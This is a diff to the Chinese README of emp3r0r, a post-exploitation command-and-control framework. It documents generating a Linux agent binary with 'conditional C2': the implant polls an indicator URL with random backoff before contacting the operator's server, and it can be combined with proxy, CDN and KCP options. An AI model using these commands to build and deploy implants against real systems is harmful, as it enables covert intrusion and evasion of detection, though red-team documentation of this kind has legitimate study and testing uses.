@@ -101,13 +101,22 @@ emp3r0r server --c2-hosts 'your.domain.com' --port 12345 --operators 2
 emp3r0r client --c2-port 12345 --server-wg-key 'key...' --c2-host your.domain.com
 ```
 
-### 生成 Agent 可执行文件
+### 生成 Agent 可执行文件（启用条件 C2）
+
+在控制台使用 `generate` 并设置指示器 URL + 非零等待窗口，只有当指示器在线时才连 C2。
 
 ```bash
-generate -h
+# 在 emp3r0r 控制台
+generate --type linux_executable --arch amd64 \
+	--indicator https://example.com/ok.txt \
+	--indicator-wait-min 60 --indicator-wait-max 180
 ```
 
-agent 二进制文件将保存在 `~/.emp3r0r` 中。
+- `--indicator`：agent 在连 C2 前轮询的 URL。
+- `--indicator-wait-min/--indicator-wait-max`：随机回退区间；**wait-max 必须 > 0**，否则条件 C2 不生效。
+- 可按需叠加 `--proxy`、`--cdn`、`--kcp` 等；更多见 `generate -h`。
+
+生成的 agent 二进制保存在 `~/.emp3r0r`（默认工作区）。
 
 ---
 
